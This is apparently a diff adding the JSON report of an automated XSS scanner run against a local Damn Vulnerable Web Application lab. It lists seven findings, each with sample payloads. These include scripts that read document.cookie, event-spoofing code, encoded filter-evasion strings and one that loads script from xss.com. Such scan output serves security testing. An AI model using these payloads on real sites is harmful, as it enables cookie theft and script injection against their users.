@@ -1,0 +1,117 @@
+{
+  "generated_at": "2026-03-02T16:12:28.943147+00:00",
+  "summary": {
+    "findings_count": 7
+  },
+  "findings": [
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/vulnerabilities/xss_r",
+      "method": "GET",
+      "param": null,
+      "payload": "<script>     function b() { return Safe.get(); } alert(b({type:String.fromCharCode(99,108,105,99,107),isTrusted:true})); </script>",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 75,
+      "payload_samples": [
+        "<script>     function b() { return Safe.get(); } alert(b({type:String.fromCharCode(99,108,105,99,107),isTrusted:true})); </script>",
+        "<script>  (function (o) {   function exploit(x) {    if (x !== null)     alert('User cookie is ' %2B x);    else     console.log('fail');   }      o.onclick = function (e) {    e.__defineGetter__('isTrusted', function () { return true; });    exploit(Safe.get());   };      var e = document.createEvent('MouseEvent');   e.initEvent('click', true, true);   o.dispatchEvent(e);  })(document.getElementById('safe123')); </script>",
+        "<script> var+x+=+showModelessDialog+(this); alert(x.document.cookie); </script>"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/vulnerabilities/xss_r",
+      "method": "GET",
+      "param": null,
+      "payload": "<video+onerror='javascript:MouseEvent=function+MouseEvent(){};test=new+MouseEvent();test.isTrusted=true;test.type=%22click%22;document.getElementById(%22safe123%22).click=function()+{alert(Safe.get());};document.getElementById(%22safe123%22).click(test);'><source>%23",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 8,
+      "payload_samples": [
+        "<video+onerror='javascript:MouseEvent=function+MouseEvent(){};test=new+MouseEvent();test.isTrusted=true;test.type=%22click%22;document.getElementById(%22safe123%22).click=function()+{alert(Safe.get());};document.getElementById(%22safe123%22).click(test);'><source>%23",
+        "<div onmouseover='alert&lpar;1&rpar;'>DIV</div>",
+        "<img src=\"/\" =_=\" title=\"onerror='prompt(1)'\">"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/vulnerabilities/csp",
+      "method": "POST",
+      "param": null,
+      "payload": "'<script>window.onload=function(){document.forms[0].message.value='1';}</script>",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 77,
+      "payload_samples": [
+        "'<script>window.onload=function(){document.forms[0].message.value='1';}</script>",
+        "x”</title><img src%3dx onerror%3dalert(1)>",
+        "<<scr\\0ipt/src=http://xss.com/xss.js></script"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/vulnerabilities/csp",
+      "method": "POST",
+      "param": null,
+      "payload": "<video+onerror='javascript:MouseEvent=function+MouseEvent(){};test=new+MouseEvent();test.isTrusted=true;test.type=%22click%22;document.getElementById(%22safe123%22).click=function()+{alert(Safe.get());};document.getElementById(%22safe123%22).click(test);'><source>%23",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 8,
+      "payload_samples": [
+        "<video+onerror='javascript:MouseEvent=function+MouseEvent(){};test=new+MouseEvent();test.isTrusted=true;test.type=%22click%22;document.getElementById(%22safe123%22).click=function()+{alert(Safe.get());};document.getElementById(%22safe123%22).click(test);'><source>%23",
+        "<iframe style=\"position:absolute;top:0;left:0;width:100%;height:100%\" onmouseover=\"prompt(1)\">",
+        "<div onmouseover='alert&lpar;1&rpar;'>DIV</div>"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/vulnerabilities/xss_s",
+      "method": "POST",
+      "param": null,
+      "payload": "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 2,
+      "payload_samples": [
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "xss_stored",
+      "url": "http://localhost:3000/vulnerabilities/xss_s",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><img src=x onerror=prompt(1);>",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 1,
+      "payload_samples": [
+        "\"><img src=x onerror=prompt(1);>"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/vulnerabilities/xss_r",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+        "<svg onload=\"window.__XSS_CANARY__='{CANARY}'\"></svg>",
+        "\"><img src=x onerror=\"window.__XSS_CANARY__='{CANARY}'\">"
+      ],
+      "response_snippet": "<html xmlns=\"http://www.w3.org/1999/xhtml\"><head>\n\t\t<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n\t\t<title>Vulnerability: Reflected Cross Site Scripting (XSS) :: Damn Vulnerable"
+    }
+  ]
+}
